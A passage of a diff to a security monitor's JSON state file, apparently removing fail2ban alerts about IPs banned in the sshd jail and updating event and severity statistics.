-        {
-          "timestamp": "2025-12-28T17:50:26.651Z",
-          "message": "Banned 167.71.9.240 in jail sshd",
-          "source": "fail2ban"
-        }
-      ],
-      "status": "new",
-      "acknowledged": false
-    },
-    {
-      "id": "ALERT-1766944109024-88yf",
-      "timestamp": "2025-12-28T17:48:29.024Z",
-      "ruleId": "IP_BANNED",
-      "ruleName": "IP Banned by Fail2ban",
-      "severity": "medium",
-      "category": "security",
-      "eventCount": 1,
-      "sourceIPs": [
-        "152.53.184.147"
-      ],
-      "users": [],
-      "groupInfo": null,
-      "evidence": [
-        {
-          "timestamp": "2025-12-28T17:48:28.546Z",
-          "message": "Banned 152.53.184.147 in jail sshd",
-          "source": "fail2ban"
-        }
-      ],
-      "status": "new",
-      "acknowledged": false
-    },
-    {
-      "id": "ALERT-1766944019031-3dgn",
-      "timestamp": "2025-12-28T17:46:59.031Z",
-      "ruleId": "IP_BANNED",
-      "ruleName": "IP Banned by Fail2ban",
-      "severity": "medium",
-      "category": "security",
-      "eventCount": 1,
-      "sourceIPs": [
-        "204.76.203.83"
-      ],
-      "users": [],
-      "groupInfo": null,
-      "evidence": [
-        {
-          "timestamp": "2025-12-28T17:45:59.226Z",
-          "message": "Banned 204.76.203.83 in jail sshd",
-          "source": "fail2ban"
-        }
-      ],
-      "status": "new",
-      "acknowledged": false
-    },
-    {
-      "id": "ALERT-1766943958959-82dn",
-      "timestamp": "2025-12-28T17:45:58.959Z",
-      "ruleId": "IP_BANNED",
-      "ruleName": "IP Banned by Fail2ban",
-      "severity": "medium",
-      "category": "security",
-      "eventCount": 1,
-      "sourceIPs": [
-        "45.135.232.92"
-      ],
-      "users": [],
-      "groupInfo": null,
-      "evidence": [
-        {
-          "timestamp": "2025-12-28T17:45:33.984Z",
-          "message": "Banned 45.135.232.92 in jail sshd",
-          "source": "fail2ban"
-        }
-      ],
-      "status": "new",
-      "acknowledged": false
-    },
-    {
-      "id": "ALERT-1766943838866-qth0",
-      "timestamp": "2025-12-28T17:43:58.866Z",
-      "ruleId": "IP_BANNED",
-      "ruleName": "IP Banned by Fail2ban",
-      "severity": "medium",
-      "category": "security",
-      "eventCount": 1,
-      "sourceIPs": [
-        "80.94.93.119"
-      ],
-      "users": [],
-      "groupInfo": null,
-      "evidence": [
-        {
-          "timestamp": "2025-12-28T17:43:29.719Z",
-          "message": "Banned 80.94.93.119 in jail sshd",
-          "source": "fail2ban"
-        }
-      ],
-      "status": "new",
-      "acknowledged": false
-    },
-    {
-      "id": "ALERT-1766943568854-x3sb",
-      "timestamp": "2025-12-28T17:39:28.854Z",
-      "ruleId": "IP_BANNED",
-      "ruleName": "IP Banned by Fail2ban",
-      "severity": "medium",
-      "category": "security",
-      "eventCount": 1,
-      "sourceIPs": [
-        "167.71.9.240"
-      ],
-      "users": [],
-      "groupInfo": null,
-      "evidence": [
-        {
-          "timestamp": "2025-12-28T17:39:21.000Z",
-          "message": "Banned 167.71.9.240 in jail sshd",
-          "source": "fail2ban"
-        }
-      ],
-      "status": "new",
-      "acknowledged": false
     }
   ],
   "stats": {
-    "totalEvents": 9421309,
+    "totalEvents": 11204659,
     "eventsBySource": {
-      "fail2ban": 1546431,
-      "nginx-access": 4867227,
-      "nginx-error": 2278683,
-      "dpkg": 728968
+      "fail2ban": 1693257,
+      "nginx-access": 5682450,
+      "nginx-error": 3027886,
+      "dpkg": 801066
     },
     "eventsBySeverity": {
-      "critical": 18953,
-      "high": 1528674,
-      "medium": 2567535,
-      "low": 3429889,
-      "info": 1876258
+      "critical": 23249,
+      "high": 1736221,
+      "medium": 3322586,
+      "low": 4035945,
+      "info": 2086658
     },
-    "alertsGenerated": 3948,
-    "correlationsMatched": 3948
+    "alertsGenerated": 4025,
+    "correlationsMatched": 4025
   },
-  "lastSaved": "2025-12-31T16:38:27.073Z"
+  "lastSaved": "2026-01-02T15:17:01.182Z"
 }
